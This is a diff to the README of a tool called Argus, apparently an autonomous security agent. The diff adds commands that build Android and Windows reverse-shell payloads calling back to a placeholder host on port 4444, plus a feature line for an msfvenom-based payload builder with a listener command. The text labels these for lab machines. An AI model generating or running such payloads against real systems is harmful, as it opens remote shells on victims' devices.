@@ -67,6 +67,10 @@ Other useful commands:
 python3 main.py hud       # a small always-on-top control panel
 python3 main.py memory    # what Argus learned before
 python3 main.py lessons   # fixes it learned from past failures
+
+# Build a reverse-shell payload for YOUR lab machines:
+python3 main.py payload --platform android --lhost <YOUR-IP> --lport 4444
+python3 main.py payload --platform windows --lhost <YOUR-IP> --lport 4444
 ```
 
 ---
@@ -84,6 +88,7 @@ python3 main.py lessons   # fixes it learned from past failures
 - **GUI control** - opens apps, types, clicks and screenshots on your desktop
 - **Self-healing** - when a step fails it tries another tool, installs what's missing, and remembers the fix
 - **Reports** - a Markdown report + SARIF file for every run
+- **Payload builder** - Android APK, Windows EXE, Linux ELF and macOS payloads with msfvenom, plus the matching listener command
 
 ---
 
